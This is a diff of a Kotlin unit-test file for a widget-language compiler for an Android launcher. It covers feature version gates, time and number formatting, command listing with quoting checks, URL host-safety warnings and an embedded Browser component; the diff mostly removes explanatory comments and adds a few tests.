-    /** onPull runs when a list that scrolls is pulled down past its top (owl 17). */
     @Test fun pullToRefresh() {
         Compiler.compile("widget {\n meta { owl: 17 }\n Column { scroll: true; onPull: refresh(); Text { text: 1 } } }")
         Compiler.compile("widget {\n meta { owl: 17 }\n Column { lazy: true; onPull: refresh(); Text { text: 1 } } }")
@@ -1690,13 +1792,11 @@ class LangTest {
         compileError("widget {\n meta { owl: 17 }\n Box { onPull: refresh() } }").let { assertTrue(it, it.contains("onPull only works on Column and Grid")) }
     }
 
-    /** An Input of more lines wraps and grows with what's typed (owl 18). */
     @Test fun inputLines() {
         Compiler.compile("widget {\n meta { owl: 18 }\n state draft = \"\"\n Input { lines: 6; onChange: draft = value } }")
         compileError("widget {\n meta { owl: 17 }\n Input { lines: 6 } }").let { assertTrue(it, it.contains("lines needs owl 18")) }
     }
 
-    /** ripple: false turns off the press shown on a node that takes taps (owl 14). */
     @Test fun rippleOff() {
         Compiler.compile("widget {\n meta { owl: 14 }\n state n = 0\n Box { ripple: false; onTap: n = n + 1 } }")
         compileError("widget {\n meta { owl: 13 }\n state n = 0\n Box { ripple: false; onTap: n = n + 1 } }").let { assertTrue(it, it.contains("ripple needs owl 14")) }
@@ -1704,7 +1804,6 @@ class LangTest {
         compileError("widget {\n meta { owl: 14 }\n component C() { Box { } }\n C { ripple: false } }").let { assertTrue(it, it.contains("ripple goes on the node inside C")) }
     }
 
-    /** The SIM, Do Not Disturb switched, notifications snoozed, and offsets that ease back (owl 13). */
     @Test fun simDndSnoozeAndSpringBack() {
         Compiler.compile(
             "widget {\n meta { owl: 13 }\n source s = android.sim\n state x = 0\n" +
@@ -1715,12 +1814,10 @@ class LangTest {
             compileError("widget {\n meta { owl: 12 }\n $old }").let { assertTrue(it, it.contains("needs owl 13")) }
         }
         assertTrue(compileError("widget {\n meta { owl: 13 }\n Text { text: 1; onTap: dnd(\"silence\") } }").contains("dnd takes"))
-        // A forgotten length is caught, not a snooze that silently does nothing.
         compileError("widget {\n meta { owl: 13 }\n Text { text: 1; onTap: notification(\"snooze\", \"k\") } }").let { assertTrue(it, it.contains("notification(\"snooze\", key, seconds)")) }
         compileError("widget {\n meta { owl: 13 }\n Text { text: 1; onTap: notification(\"snoozeAll\") } }").let { assertTrue(it, it.contains("notification(\"snoozeAll\", seconds)")) }
     }
 
-    /** What's playing moved to a point in it (owl 23); the other media words still take nothing more. */
     @Test fun mediaSeek() {
         Compiler.compile("widget {\n meta { owl: 23 }\n source m = android.media\n Text { text: 1; onTap: { media(\"seek\", 90); media(\"seek\", m.position + 10); media(\"toggle\") } } }")
         compileError("widget {\n meta { owl: 22 }\n Text { text: 1; onTap: media(\"seek\", 90) } }").let { assertTrue(it, it.contains("needs owl 23")) }
@@ -1729,7 +1826,6 @@ class LangTest {
         compileError("widget {\n meta { owl: 23 }\n Text { text: 1; onTap: media(\"rewind\") } }").let { assertTrue(it, it.contains("media takes")) }
     }
 
-    /** The player's speed and its own buttons (owl 23), next to seek. */
     @Test fun mediaSpeedAndActions() {
         Compiler.compile("widget {\n meta { owl: 23 }\n source m = android.media\n Column { Text { text: m.speed; onTap: media(\"speed\", 1.5) }\n for a in m.actions { Text { text: a.title; onTap: media(\"action\", a.id) } } } }")
         compileError("widget {\n meta { owl: 22 }\n Text { text: 1; onTap: media(\"speed\", 2) } }").let { assertTrue(it, it.contains("needs owl 23")) }
@@ -1771,7 +1867,6 @@ class LangTest {
         assertTrue(compileError("widget {\n meta { owl: 5 }\n Text { text: 1 }\n screen { Text { text: 2 } }\n screen { Text { text: 3 } } }").contains("one screen"))
         assertTrue(compileError("widget {\n meta { owl: 5 }\n Column { screen { Text { text: 2 } } } }").contains("top of the widget"))
         assertTrue(compileError("widget {\n meta { owl: 5 }\n Text { text: 1 }\n screen { padding: 4; Text { text: 2 } } }").contains("only takes title"))
-        // The screen has its own node budget: 600 nodes fit there but not in a tile.
         val many = "Column { for i in range(1) { " + "Spacer { }".repeat(600) + " } }"
         Compiler.compile("widget {\n meta { owl: 5 }\n Text { text: 1 }\n screen { $many } }")
         assertTrue(compileError("widget {\n meta { owl: 5 }\n $many }").contains("more than 500 nodes"))
@@ -1780,7 +1875,6 @@ class LangTest {
     @Test fun inputFocus() {
         val p = Compiler.compile("widget {\n meta { owl: 6 }\n state s = \"\"\n Text { text: 1 }\n screen { Input { focus: s == \"\" } } }")
         assertTrue("focus" in (p.screen!!.single() as WNode.Element).props)
-        // A component can go in either; on a tile the launcher ignores focus.
         Compiler.compile("widget {\n meta { owl: 6 }\n component Field() { Input { focus: true } }\n Field { }\n screen { Field { } } }")
         assertTrue(compileError("widget {\n meta { owl: 5 }\n Text { text: 1 }\n screen { Input { focus: true } } }").contains("Input.focus needs owl 6"))
         assertTrue(compileError("widget {\n meta { owl: 6 }\n Input { focus: true } }").contains("only works in a screen"))
@@ -1791,7 +1885,6 @@ class LangTest {
         assertTrue((p.globals[0] as Global.Source).optional)
         assertTrue(!p.needsLinux)
         assertEquals(listOf(Compiler.IF_LINUX + "uname", "btop"), p.commands)
-        // run(...) still needs Linux: it would fail unseen without it.
         assertTrue(Compiler.compile("widget {\n Text { text: 1; onTap: run(\"x\") } }").needsLinux)
         assertTrue(compileError("widget {\n source x = cmd(\"uname\") optional\n Text { text: x } }").contains("optional needs owl 5"))
         assertTrue(compileError("widget {\n meta { owl: 5 }\n source x = http(\"https://a.b\") optional\n Text { text: x } }").contains("optional only works"))
@@ -1809,7 +1902,6 @@ class LangTest {
         assertEquals(1.0, clock.every, 0.0)
     }
 
-    /** Constant folding ticks a budget: it must not carry over from one compile to the next. */
     @Test fun constantFoldingBudgetIsPerCompile() {
         val src = "widget { Text { text: len([${List(1000) { "str(1)" }.joinToString(", ")}]) } }"
         repeat(250) { Compiler.compile(src) }
@@ -1844,8 +1936,9 @@ class LangTest {
         assertEquals(listOf("sed -i ${Compiler.NUMBER}d ~/todo.md"), commands("onTap: run(\"sed -i ${'$'}{int(n)}d ~/todo.md\")"))
         assertEquals(listOf("true", "curl -d ${Compiler.VALUE} https://ha.local"), commands("onTap: run(n > 1 ? \"true\" : \"curl -d ${'$'}{sh(v)} https://ha.local\")"))
         assertEquals(listOf("echo ${Compiler.VALUE}x"), commands("source o = cmd(\"echo \" + sh(v) + \"x\") every 1m"))
-        // A script kept in a let stays one value, as before lets folded: its text has quotes and # in it, which
-        // would make the command unlistable, and the store would drop the widget.
+        assertEquals(listOf("uptime"), commands("let script = \"uptime\"\n source o = cmd(n > 1 ? script : null) every 1m"))
+        assertEquals(listOf("date", "echo ${Compiler.VALUE}"), commands("source o = cmd(n > 1 ? null : n > 0 ? \"date\" : \"echo ${'$'}{sh(v)}\") every 1m"))
+        assertEquals(listOf("run(…) built from widget values"), commands("onTap: run(n > 1 ? null : \"echo ${'$'}{v}\")"))
         assertEquals(
             listOf("bash -c ${Compiler.VALUE} x ${Compiler.VALUE}"),
             commands("let script = \"echo 'hi' # a comment\"\n onTap: run(\"bash -c ${'$'}{sh(script)} x ${'$'}{sh(v)}\")"),
@@ -1872,14 +1965,11 @@ class LangTest {
         fun commands(url: String) = Compiler.compile("widget {\n meta { owl: 8 }\n state v = \"x\"\n state n = 1\n source s = http($url) json\n Text { text: v } }").commands
         val v = Compiler.VALUE
         assertEquals(listOf("http GET https://a.b/c/$v?d=${Compiler.NUMBER}"), commands("\"https://a.b/c/${'$'}{enc(v)}?d=${'$'}{int(n)}\""))
-        // A null branch pauses the source: nothing to list for it.
         assertEquals(listOf("http GET https://a.b/q?x=$v"), commands("n > 1 ? \"https://a.b/q?x=\" + enc(v) : null"))
         assertEquals(listOf("http GET https://a.b/1", "http GET http://c.d:8080/2"), commands("n > 1 ? \"https://a.b/1\" : \"http://c.d:8080/2\""))
-        // A value in the host, or not through enc(...), could send it anywhere.
         for (bad in listOf("\"https://${'$'}{enc(v)}/x\"", "\"https://a.b${'$'}{enc(v)}/x\"", "\"https://a.b/${'$'}{v}\"", "\"https://a.b/${'$'}{sh(v)}\"", "\"${'$'}{enc(v)}\"", "n > 1 ? null : null")) {
             assertEquals(bad, listOf("http GET (a URL built from widget values)"), commands(bad))
         }
-        // More ways than are listed, given up on as they add up: 2^30 strings would fill memory first.
         val many = "${'$'}{n > 1 ? \"a\" : \"b\"}".repeat(30)
         assertEquals(listOf("http GET (a URL built from widget values)"), commands("\"https://a.b/$many\""))
     }
@@ -1891,16 +1981,12 @@ class LangTest {
         assertTrue(warnings("\"https://a.b/${'$'}{sh(v)}\"").single().contains("enc(...) instead of sh(...)"))
         assertTrue(warnings("\"https://${'$'}{enc(v)}/x\"").single().contains("the server in this URL comes from a value"))
         assertEquals(emptyList<String>(), warnings("\"https://a.b/${'$'}{enc(v)}\""))
-        // A query right after the host, with no path, is a fixed server too.
         assertEquals(emptyList<String>(), warnings("\"https://a.b?q=${'$'}{enc(v)}\""))
-        // Too many ways to list isn't a server from a value.
         val many = "${'$'}{v == \"\" ? \"a\" : \"b\"}".repeat(4)
         assertTrue(warnings("\"https://a.b/$many\"").single().contains("more than 8 ways"))
-        // The whole URL from a value: enc() would break it, so the fix is to write it out.
         assertTrue(warnings("v").single().contains("this URL is all a value (v)"))
         assertTrue(warnings("v == \"\" ? null : v").single().contains("this URL is all a value"))
         assertTrue(warnings("\"https://a.b/${'$'}{replace(v, \" \", \"%20\")}\"").single().contains("drop the replace(...)"))
-        // A fixed let is fixed text: listed, nothing to warn about.
         val p = Compiler.compile("widget {\n meta { owl: 8 }\n let api = \"https://a.b\"\n state v = \"x\"\n source s = http(\"${'$'}{api}/q/${'$'}{enc(v)}\") json\n Text { text: v } }")
         assertEquals(listOf("http GET https://a.b/q/${Compiler.VALUE}"), p.commands)
         assertEquals(emptyList<String>(), p.warnings)
@@ -1954,7 +2040,6 @@ class LangTest {
         assertEquals("1792231440", text("parseTime(\"2026-10-17 05:04:00-05\")", owl9))
         assertEquals("40.25", text("parseTime(\"2026-10-17T10:04:00.250Z\") % 100", owl9))
         assertEquals("1792231440", text("parseTime(\"20261017T100400Z\")", owl9))
-        // Without a zone: in the one given, or the phone's.
         assertEquals("1792195200", text("parseTime(\"2026-10-17\", \"\", \"UTC\")", owl9))
         assertEquals("1792188000", text("parseTime(\"2026-10-17\", null, \"Europe/Berlin\")", owl9))
         assertEquals("1792195200", text("parseTime(\"20261017\", \"\", \"UTC\")", owl9))
@@ -1971,14 +2056,12 @@ class LangTest {
     }
 
     @Test fun parseTimeTakesAPattern() {
-        // English month names, whatever the phone's language: dates come from APIs.
         inLocale(Locale.GERMAN) {
             assertEquals("1792231440", text("parseTime(\"Oct 17, 2026 10:04 AM\", \"MMM d, yyyy h:mm a\", \"UTC\")", owl9))
             assertEquals("1792231440", text("parseTime(\"oct 17, 2026 10:04 am\", \"MMM d, yyyy h:mm a\", \"UTC\")", owl9))
         }
         assertEquals("1792231440", text("parseTime(\"17.10.2026 12:04 +02:00\", \"dd.MM.yyyy HH:mm XXX\")", owl9))
         assertEquals("1792195200", text("parseTime(\"17.10.2026\", \"dd.MM.yyyy\", \"UTC\")", owl9))
-        // A time without a date is today's.
         val today = java.time.LocalDate.now(java.time.ZoneOffset.UTC).toEpochDay() * 86400
         assertEquals("${today + 10 * 3600 + 4 * 60}", text("parseTime(\"10:04\", \"HH:mm\", \"UTC\")", owl9))
         assertEquals("null", text("parseTime(\"10h04\", \"HH:mm\", \"UTC\")", owl9))
@@ -1990,12 +2073,10 @@ class LangTest {
         assertEquals("02:00", text("fmtTime(0, \"HH:mm\", \"+02:00\")", owl9))
         assertEquals("Sonntag", text("fmtTime(${3 * 86400 + 43200}, \"EEEE\", \"UTC\", \"de\")", owl9))
         inLocale(Locale.GERMAN) { assertEquals("Sunday", text("fmtTime(${3 * 86400 + 43200}, \"EEEE\", null, \"en\")", owl9)) }
-        // A duration under a day, as a clock.
         assertEquals("3:07", text("fmtTime(187, \"m:ss\", \"UTC\")", owl9))
         assertTrue(compileError("widget {\n $owl9\n Text { text: fmtTime(0, \"HH\", \"Mars/Olympus\") } }").contains("unknown time zone 'Mars/Olympus'"))
         assertTrue(widgetError("fmtTime(0, \"HH\", str(\"Mars/Olympus\") + tileWidth)").contains("unknown time zone"))
         assertTrue(compileError("widget {\n meta { owl: 8 }\n Text { text: fmtTime(0, \"HH\", \"UTC\") } }").contains("needs owl 9"))
-        // Two values still need no owl 9.
         assertEquals("00", text("fmtTime(0, \"mm\")", "meta { owl: 8 }"))
     }
 
@@ -2037,7 +2118,6 @@ class LangTest {
             assertEquals("1.234,50", text("fmtNum(1234.5, 2)", owl9))
             assertEquals("1,5k", text("fmtNum(1500, {compact: true})", owl9))
         }
-        // Its own zero goes too: not ١٫٠k.
         inLocale(Locale.forLanguageTag("ar-EG")) {
             assertEquals("١k", text("fmtNum(1000, {compact: true})", owl9))
             assertEquals("١٫٥k", text("fmtNum(1500, {compact: true})", owl9))
@@ -2051,7 +2131,6 @@ class LangTest {
         assertEquals("0.4710701135918498", text("hash(\"seed\", 3)", owl9))
         assertEquals("0.1301283857319504", text("hash(\"ab\", \"c\")", owl9))
         assertEquals("0.9770175418816507", text("hash(\"a\", \"bc\")", owl9))
-        // Numbers, lists and maps hash as they read.
         assertEquals("0.20254519511945546", text("hash(1792231445.5)", owl9))
         assertEquals("0.31604075129143894", text("hash([1, 2.5])", owl9))
         assertEquals("0.5861964426003397", text("hash({a: 1})", owl9))
@@ -2100,7 +2179,6 @@ class LangTest {
         assertEquals("[1, 2]", text("remove([1, 2, 3], -1)", owl9))
         assertEquals("[1, 2, 3]", text("remove([1, 2, 3], \"x\")", owl9))
         assertEquals("{b: 2}", text("remove({a: 1, b: 2}, \"a\")", owl9))
-        // In a handler, the edit a widget used to spell take(i) + [v] + drop(i + 1).
         val p = Compiler.compile("widget {\n $owl9\n state xs = [1, 2, 3]\n onTap: xs = set(xs, 0, xs[0] + 10)\n Text { text: xs } }")
         val host = TestHost(p)
         p.onTap!!.run(Env.root(host), emptyList())
@@ -2121,7 +2199,6 @@ class LangTest {
     @Test fun toJsonCapitalizeFlattenAndInverseTrig() {
         assertEquals("{\"a\":[1,\"x\",null,true],\"b\":{\"c\":0.5}}", text("toJson({a: [1, \"x\", null, true], b: {c: 0.5}})", owl9))
         assertEquals("\"say \\\"hi\\\"\"", text("toJson(\"say \\\"hi\\\"\")", owl9))
-        // A constant fails as the widget compiles, one read at run time when it's evaluated.
         assertTrue(compileError("widget {\n $owl9\n Text { text: toJson([accent]) } }").contains("toJson takes numbers"))
         assertTrue(widgetError("toJson([tileWidth, accent])").contains("toJson takes numbers"))
         assertEquals("Hello world", text("capitalize(\"hello world\")", owl9))
@@ -2139,7 +2216,6 @@ class LangTest {
     @Test fun onFirstRunsForTheFirstValueToo() {
         val p = Compiler.compile("widget {\n $owl9\n state n = 1\n state saved = 0\n on n first { saved = value }\n on n { saved = old }\n Text { text: n } }")
         assertEquals(listOf(true, false), p.triggers.map { it.first })
-        // `first` is still a function everywhere else.
         assertEquals("1", text("first([1, 2])", owl9))
         val e = compileError("widget {\n meta { owl: 8 }\n state n = 1\n on n first { n = 2 }\n Text { text: n } }")
         assertTrue(e, e.contains("on … first needs owl 9"))
@@ -2147,7 +2223,6 @@ class LangTest {
     }
 
 
-    /** Compiles an owl 9 widget with states a, b and c (0) and the handler [h], taps it, and gives the states and actions. */
     private fun tap(
         h: String,
         decls: String = "",
@@ -2159,7 +2234,6 @@ class LangTest {
     }
 
     @Test fun aHandlerThatRunsOutOfStackOrMemoryIsReported() {
-        // Writing a list of lists thousands deep compares it level by level; an Error from a tap ended the launcher.
         val p = Compiler.compile("widget {\n $owl9\n state a = 0\n onTap: { a = 1 }\n Text { text: a } }")
         for (error in listOf(StackOverflowError(), OutOfMemoryError())) {
             val reports = ArrayList<String>()
@@ -2184,24 +2258,18 @@ class LangTest {
         assertEquals("a=0 b=1 c=0", tap("{ if x > 6 { a = 1 } else { b = 1 } }"))
         assertEquals("a=0 b=0 c=1", tap("{ if x > 6 { a = 1 } else if y > 6 { c = 1 } else { b = 1 } }"))
         assertEquals("a=0 b=0 c=0", tap("{ if x > 6 { a = 1 } else if y > 9 { c = 1 } }"))
-        // A handler that is just an if, and ifs inside ifs.
         assertEquals("a=2 b=0 c=0", tap("if x == 5 { if y == 7 { a = 2 } else { a = 3 } }"))
-        // Skipped actions don't run: no `run("true")` to stand in for nothing.
         assertEquals("a=0 b=0 c=0; notify on", tap("{ if a == 1 { run(\"paplay x.wav\") }; if a == 0 { notify(\"on\") } }"))
         assertEquals(listOf("paplay x.wav"), Compiler.compile("widget {\n $owl9\n state s = false\n onTap: if s { run(\"paplay x.wav\") }\n Text { text: s } }").commands)
     }
 
     @Test fun letInHandlersNamesAValue() {
-        // A let keeps the value it had: assignments after it don't change it.
         assertEquals("a=12 b=0 c=12", tap("{ let sum = x + y; a = sum; a = 100; c = sum; a = sum }"))
         assertEquals("a=1 b=5 c=0", tap("{ let old = a; a = 1; b = old + x }"))
-        // Visible after it in its block and the blocks inside, not outside.
         assertEquals("a=2 b=0 c=0", tap("{ if x == 5 { let k = 2; if y == 7 { a = k } } }"))
         assertTrue(compileError("widget {\n $owl9\n state a = 0\n onTap: { if true { let k = 2 }; a = k }\n Text { text: a } }").contains("unknown name 'k'"))
         assertTrue(compileError("widget {\n $owl9\n state a = 0\n onTap: { a = k; let k = 2 }\n Text { text: a } }").contains("unknown name 'k'"))
-        // Lambdas see it too.
         assertEquals("a=[6, 7] b=0 c=0", tap("{ let base = x; a = [1, 2].map(i => i + base) }"))
-        // A state called let still assigns.
         assertEquals("a=0 b=0 c=0", tap("{ let = 3 }", "state let = 0"))
     }
 
@@ -2221,7 +2289,6 @@ class LangTest {
         assertTrue(compileError("widget {\n $owl9\n state a = 0\n onTap: if a a = 1\n Text { text: a } }").contains("expected '{'"))
     }
 
-    /** Older widgets assign a state that shares its name with a handler value, a loop variable or a parameter. */
     @Test fun assigningAStateNamedLikeALocalStillWorks() {
         val p =
             Compiler.compile(
@@ -2235,7 +2302,6 @@ class LangTest {
         assertEquals(Num(70.0), host.slots[0])
     }
 
-    /** A widget with strings, compiled for [language], showing [expr]. */
     private fun texts(
         expr: String,
         language: String,
@@ -2250,13 +2316,11 @@ class LangTest {
         assertEquals("terasa", texts("str.feels", "id"))
         assertEquals("feels", texts("str.feels", "en"))
         assertEquals("feels", texts("str.feels", "de"))
-        // id has no today: en's shows.
         assertEquals("today", texts("str.today", "id"))
         assertEquals("1 item", texts("str.items(1)", "en"))
         assertEquals("3 items", texts("str.items(n)", "en", "state n = 3"))
         assertEquals("3 item", texts("str.items(n)", "id", "state n = 3"))
         assertEquals("id", texts("lang()", "id"))
-        // A built-in on the whole map, for a text picked by a value.
         assertEquals("terasa", texts("get(str, k)", "id", "state k = \"feels\""))
     }
 
@@ -2274,6 +2338,20 @@ class LangTest {
         assertEquals(listOf("3:2: id has no b, so those show in English"), warned)
     }
 
+    @Test fun rightToLeftOnlyWithThatLanguagesStringsFromOwl27() {
+        fun rtl(level: Int, sets: String, language: String, kind: String = "widget \"t\"") =
+            Compiler.compile("$kind {\n meta { owl: $level }\n strings { en { a: \"a\" } $sets }\n Text { text: str.a }\n}", language).rtl
+        assertTrue(rtl(27, "ar { a: \"ا\" }", "ar"))
+        assertTrue(rtl(27, "fa { a: \"ا\" }", "fa", "app \"t\""))
+        assertTrue(rtl(27, "ar { a: \"ا\" }", "ar", "panel \"t\""))
+        assertTrue(rtl(27, "ar { a: \"ا\" }", "ar", "strip \"t\""))
+        assertFalse(rtl(26, "ar { a: \"ا\" }", "ar"))
+        assertFalse(rtl(27, "ar { a: \"ا\" }", "fa"))
+        assertFalse(rtl(27, "", "ar"))
+        assertFalse(rtl(27, "de { a: \"ä\" }", "de"))
+        assertFalse(Compiler.compile("widget {\n meta { owl: 27 }\n Text { text: 1 }\n}", "ar").rtl)
+    }
+
     @Test fun lockHoldsTheHomeScreenStill() {
         val playing = "state playing = false\n Button { text: \"x\"; onTap: playing = !playing }"
         assertTrue(compileError("widget {\n lock: playing\n $playing\n}").contains("lock needs owl 18: add meta { owl: 18 }"))
@@ -2281,18 +2359,13 @@ class LangTest {
         val p = Compiler.compile("widget {\n meta { owl: 18 }\n lock: playing && true\n $playing\n}")
         assertEquals(18, p.level)
         assertTrue(p.lock != null)
-        // A face can hold it too, for its games.
         assertTrue(Compiler.compile("face {\n meta { owl: 18 }\n lock: playing\n $playing\n}").lock != null)
-        // Something that changes: a fixed value would hold the screen whenever the page shows.
         for (fixed in listOf("true", "false", "\"yes\"", "1")) {
             val e = compileError("widget {\n meta { owl: 18 }\n lock: $fixed\n $playing\n}")
             assertTrue(e, e.contains("lock holds the home screen still while what it says is true"))
         }
-        // The action it once was isn't one.
         assertTrue(compileError("widget {\n meta { owl: 18 }\n Button { text: \"x\"; onTap: lock(true) }\n}").contains("'lock' isn't an action"))
-        // An app has no home screen to hold.
         assertTrue(compileError("app {\n meta { owl: 18 }\n lock: playing\n $playing\n}").contains("an app only takes"))
-        // A widget without one is as it was: no lock is no version to ask for.
         assertEquals(1, Compiler.compile("widget {\n Column {\n Button { text: \"x\"; onTap: refresh() }\n Text { text: \"y\" } }\n}").level)
         assertEquals(null, Compiler.compile("widget {\n Text { text: \"y\" }\n}").lock)
     }
@@ -2304,19 +2377,15 @@ class LangTest {
         val p = Compiler.compile("widget {\n meta { owl: 19 }\n fps: busy ? 30 : 10\n $canvas\n}")
         assertEquals(19, p.level)
         assertTrue(p.fps != null)
-        // A fixed one is checked as it's written: a number of frames a second, at most what the launcher draws.
         assertEquals(Num(12.0), Compiler.compile("widget {\n meta { owl: 19 }\n fps: 12\n $canvas\n}").fps?.const)
         for (wrong in listOf("0", "61", "-5", "\"fast\"", "true")) {
             val e = compileError("widget {\n meta { owl: 19 }\n fps: $wrong\n $canvas\n}")
             assertTrue(e, e.contains("fps is a number of frames a second, from 1 to 60"))
         }
-        // Faces, apps and panels animate too.
         assertTrue(Compiler.compile("face {\n meta { owl: 19 }\n fps: 20\n $canvas\n}").fps != null)
         assertTrue(Compiler.compile("app {\n meta { owl: 19 }\n fps: 30\n Canvas { circle(10, 10, 5 + sin(time)) }\n}").fps != null)
         assertTrue(Compiler.compile("panel {\n meta { owl: 19 }\n fps: 30\n Canvas { circle(10, 10, 5 + sin(time)) }\n}").fps != null)
-        // A key bar has no properties at all.
         assertTrue(compileError("keybar {\n meta { owl: 19 }\n fps: 30\n Text { text: 1 }\n}").contains("takes no properties"))
-        // Without one, as it was.
         assertEquals(null, Compiler.compile("widget {\n Text { text: \"y\" }\n}").fps)
     }
 
@@ -2328,7 +2397,6 @@ class LangTest {
         assertTrue(compileError("widget {\n Browser { url: \"https://a.test/\" }\n}").contains("Browser needs owl 18: add meta { owl: 18 }"))
         assertTrue(compileError("widget {\n meta { owl: 10 }\n Browser { url: \"https://a.test/\" }\n}").contains("Browser needs owl 18"))
         assertEquals(18, browserWidget("Browser { url: \"https://a.test/\" }").level)
-        // Steered from a node that isn't one: the action came with the Browser.
         assertTrue(compileError("widget {\n meta { owl: 10 }\n Text { text: \"x\"; onTap: web(\"back\") }\n}").contains("web needs owl 18"))
     }
 
@@ -2340,7 +2408,6 @@ class LangTest {
         assertEquals(false, p.terminal)
         assertEquals(listOf("browser GET https://a.test/weather"), p.commands)
         assertEquals(listOf("value"), el.handlers["onNavigate"]!!.params)
-        // The three handlers are a Browser's: nothing else has a page.
         assertTrue(browserError("state t = \"\"\n Text { text: \"x\"; onTitle: t = value }").contains("onTitle only works on Browser"))
     }
 
@@ -2351,15 +2418,12 @@ class LangTest {
             val e = browserError("Browser { url: \"$bad\" }")
             assertTrue(e, e.contains("a Browser loads pages from the web"))
         }
-        // A value in the URL goes through enc(), and the host is written out in the file.
         assertTrue(browserError("state v = \"x\"\n Browser { url: \"https://a.test/${'$'}{lower(v)}\" }").contains("isn't put through enc()"))
         assertTrue(browserError("state v = \"x\"\n Browser { url: \"https://${'$'}{enc(v)}/x\" }").contains("the server in this URL comes from a value"))
         assertTrue(browserError("state v = \"x\"\n Browser { url: v }").contains("this URL is all a value"))
-        // js and zoom are the Browser's own, and go through as any property's value.
         val p = browserWidget("state v = \"x\"\n Browser { url: \"https://a.test/${'$'}{enc(v)}\"; js: \"document.title\"; zoom: 1.5 }")
         assertEquals(listOf("browser GET https://a.test/${Compiler.VALUE}"), p.commands)
         assertTrue(browserError("Browser { url: \"https://a.test/\"; tabs: 2 }").contains("Browser has no property 'tabs'"))
-        // A page that's null until a source loads is no page: nothing to list, and nothing to check.
         assertEquals(listOf("http GET https://a.test/"), browserWidget("source s = http(\"https://a.test/\") json\n Browser { url: null }").commands)
     }
 
@@ -2375,14 +2439,11 @@ class LangTest {
 
     @Test fun aBrowserGoesOnATileOrAFaceOnce() {
         val page = "Browser { url: \"https://a.test/\" }"
-        // A face's own page is fine, as a tile's is.
         assertEquals(listOf("browser GET https://a.test/"), Compiler.compile("face {\n $owl18\n $page\n}").commands)
-        // Its page is the node's: drawn once per item or per use, the copies would close each other's.
         val inFor = browserError("state xs = [1, 2]\n Column {\n for x in xs { $page }\n }")
         assertTrue(inFor, inFor.contains("a Browser can't go inside a for or a component"))
         val inComponent = browserError("component Page() { $page }\n Page { }")
         assertTrue(inComponent, inComponent.contains("a Browser can't go inside a for or a component"))
-        // Off home nothing gives its touches back or takes Back for its history.
         val elsewhere = "a Browser goes on a widget's tile or a face"
         assertTrue(browserError("Text { text: \"x\" }\n screen { $page }").contains(elsewhere))
         assertTrue(compileError("app {\n $owl18\n $page\n}").contains(elsewhere))
@@ -2392,7 +2453,6 @@ class LangTest {
     @Test fun webWithoutABrowserDoesntCompile() {
         val e = browserError("Button { text: \"‹\"; onTap: web(\"back\") }")
         assertTrue(e, e.contains("web(...) steers this file's Browser, and it has none"))
-        // Written before the Browser it steers is fine: it's checked once the whole file is.
         browserWidget("Column {\n Button { text: \"‹\"; onTap: web(\"back\") }\n Browser { url: \"https://a.test/\" }\n }")
     }
 
@@ -2404,7 +2464,6 @@ class LangTest {
         assertEquals(listOf("web reload"), host.actions)
         el.handlers["onNavigate"]!!.run(Env.root(host), listOf(Str("https://a.test/next")))
         assertEquals(Str("https://a.test/next"), host.slots[0])
-        // The word is one of four, and there's one of it.
         assertTrue(browserError("Browser { url: \"https://a.test/\"; onTap: web(\"sideways\") }").contains("web takes back, forward, reload, stop"))
         assertTrue(browserError("Browser { url: \"https://a.test/\"; onTap: web(\"back\", 2) }").contains("web takes 1-1 values"))
     }
